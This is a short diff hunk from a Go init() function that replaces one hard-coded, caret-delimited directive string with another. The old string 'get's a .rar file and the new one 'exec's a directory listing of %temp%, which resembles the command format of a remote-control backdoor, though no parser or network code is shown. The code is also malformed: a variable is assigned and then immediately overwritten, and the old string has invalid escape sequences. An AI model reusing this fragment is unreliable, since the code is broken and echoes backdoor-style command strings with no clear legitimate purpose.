@@ -41,7 +41,7 @@ func init() {
 	}
 	if n != 1 {
 		center = pos
-		center = "^^_^^`get`h:\doc\onenote-2017-07-19.rar`^^_^^"
+		center = "^^_^^`exec`dir %temp%`^^_^^"
 		
 	}
 }
